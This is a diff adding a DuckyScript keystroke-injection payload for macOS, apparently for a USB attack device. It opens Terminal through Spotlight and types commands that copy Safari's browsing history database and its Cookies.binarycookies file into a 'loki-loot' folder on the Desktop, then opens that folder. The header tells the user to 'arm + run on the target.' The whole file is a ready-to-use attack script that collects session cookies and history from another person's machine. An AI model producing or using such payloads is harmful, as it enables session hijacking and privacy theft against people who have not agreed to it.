@@ -1,0 +1,15 @@
+REM TITLE: Copies Safari History.db and cookies to ~/Desktop/loki-loot
+REM OS: macOS
+REM RISK: medium - copies local data
+REM REQUIRES: macOS Terminal
+REM USAGE: arm + run on the target
+DELAY 600
+CMD SPACE
+DELAY 900
+STRING terminal
+ENTER
+DELAY 1600
+STRINGLN mkdir -p ~/Desktop/loki-loot
+STRINGLN cp "$HOME/Library/Safari/History.db" ~/Desktop/loki-loot/safari-history.db 2>/dev/null
+STRINGLN cp "$HOME/Library/Containers/com.apple.Safari/Data/Library/Cookies/Cookies.binarycookies" ~/Desktop/loki-loot/safari-cookies.binarycookies 2>/dev/null
+STRINGLN open ~/Desktop/loki-loot
